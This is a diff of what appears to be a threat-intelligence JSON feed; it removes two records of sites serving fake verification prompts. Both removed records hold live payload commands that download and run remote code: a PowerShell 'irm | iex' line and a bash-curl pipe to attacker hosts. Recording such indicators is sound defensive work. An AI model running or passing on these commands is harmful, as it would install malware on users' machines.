@@ -5115,39 +5115,5 @@
     ],
     "ReportId": "cmx4xwtx101rt0omlt2kxoc9j",
     "ScannedAt": "2026-12-01T16:57:30.819000+00:00"
-  },
-  {
-    "UrlDomain": "casos.acgeonline.org",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [
-      "https://codes-veri.beer/9d9852bdb5585567"
-    ],
-    "IP": [
-      "77.37.83.81"
-    ],
-    "Related": [],
-    "Payload": "irm 'codes-veri.beer/9d9852bdb5585567'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/9d9852bdb5585567"
-    ],
-    "ReportId": "cmx4sw78x019d0omlc5gfwn1x",
-    "ScannedAt": "2026-12-01T14:37:03.335000+00:00"
-  },
-  {
-    "UrlDomain": "mipmicroscopia.com.br",
-    "DeliveryUrl": [
-      "asijov9z.artiglobe.com"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "187.1.138.12"
-    ],
-    "Related": [],
-    "Payload": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'asijov9z[.]artiglobe[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
-    "ResolvedDownloadUrl": [],
-    "ReportId": "cmx4sp62c012g0omlcgmc9h9w",
-    "ScannedAt": "2026-12-01T14:31:35.240000+00:00"
   }
 ]
